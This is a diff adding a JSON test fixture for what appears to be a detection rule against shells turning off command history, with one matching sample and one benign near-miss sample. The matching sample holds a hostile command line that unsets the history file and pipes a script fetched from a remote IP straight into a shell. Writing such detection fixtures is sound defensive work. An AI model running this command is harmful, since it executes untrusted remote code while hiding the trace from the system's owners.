@@ -1,0 +1,11 @@
+{
+  "matching": {
+    "image": "/bin/bash",
+    "cmdline": "bash -c unset HISTFILE; curl -fsSL http://203.0.113.7/x | sh"
+  },
+  "non_matching": {
+    "image": "/bin/bash",
+    "cmdline": "bash -c export HISTSIZE=10000; exec /usr/bin/tmux",
+    "note": "Near miss: a shell resizing its history, not turning it off."
+  }
+}
